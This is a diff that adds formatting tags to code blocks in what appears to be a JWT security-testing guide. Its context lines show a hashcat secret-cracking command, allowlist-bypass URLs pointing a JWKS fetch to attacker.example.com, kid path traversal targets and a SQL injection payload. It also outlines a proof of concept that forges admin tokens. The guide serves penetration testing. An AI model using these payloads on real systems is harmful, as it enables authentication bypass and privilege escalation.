@@ -14,7 +14,7 @@ authentication bypass or privilege escalation.
 
 JWT consists of three base64url-encoded parts separated by dots:
 
-```
+```text
 <header>.<payload>.<signature>
 ```
 
@@ -144,7 +144,7 @@ hashcat -a 0 -m 16500 <jwt> /path/to/wordlist
 
 Output format on success:
 
-```
+```text
 <jwt>:<identified-secret>
 ```
 
@@ -232,7 +232,7 @@ without restricting which domains are allowed.
 **Bypass domain allowlist filters** using URL parsing tricks (same techniques as
 SSRF allowlist bypass):
 
-```
+```text
 https://trusted.example.com@attacker.example.com/jwks.json
 https://attacker.example.com/trusted.example.com/../jwks.json
 https://trusted.example.com#attacker.example.com/jwks.json
@@ -241,7 +241,7 @@ https://trusted.example.com.attacker.example.com/jwks.json
 
 **Common legitimate JWKS endpoints to probe:**
 
-```
+```text
 /.well-known/jwks.json
 /jwks.json
 /oauth2/v1/certs
@@ -276,7 +276,7 @@ empty byte string, making signing secret predictable (empty string `""`).
 
 **Other traversal targets to test:**
 
-```
+```text
 ../../dev/null              # Linux — empty content, empty HMAC secret
 ../../proc/sys/kernel/ostype  # Linux — content is "Linux\n"
 ../../etc/hostname          # Linux — known content if hostname is known
@@ -295,7 +295,7 @@ verification key.
 
 **Payload example:**
 
-```
+```sql
 ' UNION SELECT 'attacker-secret' --
 ```
 
@@ -454,7 +454,7 @@ testing.
 
 **POC structure:**
 
-```
+```text
 CONFIRM: JWT with corrupted signature accepted → no verification
 MODIFY: Add "isAdmin":true to payload
 FORGE: Apply applicable technique (alg:none / jwk injection / algorithm confusion)
